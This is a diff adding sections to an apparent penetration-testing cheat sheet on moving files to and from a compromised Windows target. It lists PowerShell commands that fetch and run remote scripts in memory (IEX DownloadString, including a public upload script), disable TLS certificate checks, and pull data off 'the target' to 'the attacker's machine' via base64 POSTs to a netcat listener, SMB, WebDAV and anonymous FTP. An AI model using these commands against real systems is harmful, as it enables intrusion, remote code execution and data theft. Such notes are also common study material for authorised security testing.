@@ -116,3 +116,94 @@ Download a file using SCP
 Invoke-WebRequest using a Chrome User Agent
 
 `Invoke-WebRequest http://nc.exe -UserAgent [Microsoft.PowerShell.Commands.PSUserAgent]::Chrome -OutFile "nc.exe"	`
+
+## PowerShell Base64 Encode & Decode
+
+Encode on Linux: `cat [file] | base64 -w 0`
+Decode on Windows: `[IO.File]::WriteAllBytes("[path]", [Convert]::FromBase64String("[base64_string]"))`
+Verify MD5 Hash: `(Linux): md5sum [file]`
+Verify MD5 Hash `(Windows): Get-FileHash [path] -Algorithm md5`
+
+
+Explanation: Encodes a file into a base64 string on Linux, then decodes it back to a file on Windows. Useful for small files and when network restrictions are in place.
+
+## PowerShell Web Downloads
+
+Download File:` (New-Object Net.WebClient).DownloadFile('[URL]', '[local_path]')`
+Fileless Execution:` IEX (New-Object Net.WebClient).DownloadString('[URL]')`
+Invoke-WebRequest: `Invoke-WebRequest [URL] -OutFile [local_path]`
+Bypass IE Configuration Error: `Invoke-WebRequest [URL] -UseBasicParsing | IEX`
+Bypass SSL/TLS Errors: `[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}`
+Explanation: Leverages HTTP/HTTPS to download files or execute scripts directly from the web.
+SMB Downloads
+
+Create SMB Server (Linux): `sudo impacket-smbserver [share_name] [share_path]`
+Optional: `Set Username/Password: -user [username] -password [password]`
+Copy from SMB Server (Windows): `copy \\\[IP]\\[share_name]\\[file] [local_path]`
+Mount SMB Share (Windows): `net use [drive_letter]: \\\[IP]\\[share_name] /user:[username] [password]`
+Explanation: Sets up an SMB server on the attacker's machine to share files with the Windows target.
+FTP Downloads
+
+Install FTP Server (Linux): `sudo pip3 install pyftpdlib`
+Start FTP Server: `sudo python3 -m pyftpdlib --port 21 (Anonymous access by default)`
+Download with PowerShell:` (New-Object Net.WebClient).DownloadFile('ftp://[IP]/[file]', '[local_path]')`
+
+
+Download with FTP Client (Command File):
+`Create ftpcommand.txt:`
+`open [IP]`
+`USER anonymous`
+`binary`
+`GET [remote_file]`
+`bye`
+Execute: `ftp -v -n -s:ftpcommand.txt`
+
+Explanation: Uses the FTP protocol to transfer files from an FTP server to the Windows target.
+Upload Operations
+
+PowerShell Base64 Encode & Decode
+
+Encode on Windows:` [Convert]::ToBase64String((Get-Content -path "[path]" -Encoding byte))`
+Decode on Linux:` echo [base64_string] | base64 -d -w 0 > [file]`
+Verify MD5 Hash (Windows):` Get-FileHash [path] -Algorithm md5 | select Hash`
+Verify MD5 Hash (Linux):` md5sum [file]`
+
+Explanation: Encodes a file on Windows into a base64 string, then decodes it back to a file on Linux.
+PowerShell Web Uploads
+
+Install Upload Server (Linux):` pip3 install uploadserver`
+Start Upload Server: `python3 -m uploadserver`
+
+Download PowerShell Upload Script: `IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/PSUpload.ps1')   `
+Upload File:` Invoke-FileUpload -Uri http://[IP]:8000/upload -File [local_path]`
+
+Base64 Upload with Netcat:
+On Windows:
+`Encode: $b64 = [System.convert]::ToBase64String((Get-Content -Path '[path]' -Encoding Byte))`
+Send:` Invoke-WebRequest -Uri http://[IP]:[port]/ -Method POST -Body $b64`
+On Linux:
+` nc -lvnp [port] (Receive and decode the base64 data)`
+
+Explanation: Uses HTTP POST requests to upload files or base64 encoded data to a web server.
+SMB Uploads
+
+Set up WebDAV Server (Linux):
+`sudo pip3 install wsgidav cheroot`
+`sudo wsgidav --host=0.0.0.0 --port=80 --root=[share_path] --auth=anonymous`
+Upload with SMB/WebDAV (Windows):` copy [local_path] \\\[IP]\DavWWWRoot\ or copy [local_path] \\\[IP]\\[share_folder]\`
+
+Explanation: Uses WebDAV to enable SMB-like file uploads over HTTP when direct SMB is blocked.
+FTP Uploads
+
+Start FTP Server with Write Access: `sudo python3 -m pyftpdlib --port 21 --write`
+
+Upload with PowerShell: ` (New-Object Net.WebClient).UploadFile('ftp://[IP]/[remote_path]', '[local_path]')`
+Upload with FTP Client (Command File):
+Create ftpcommand.txt:
+`open [IP]`
+`USER anonymous`
+`binary`
+`PUT [local_path]`
+`bye`
+Execute: ftp -v -n -s:ftpcommand.txt
+Explanation: Uses the FTP protocol to upload files from the Windows target to the FTP server.
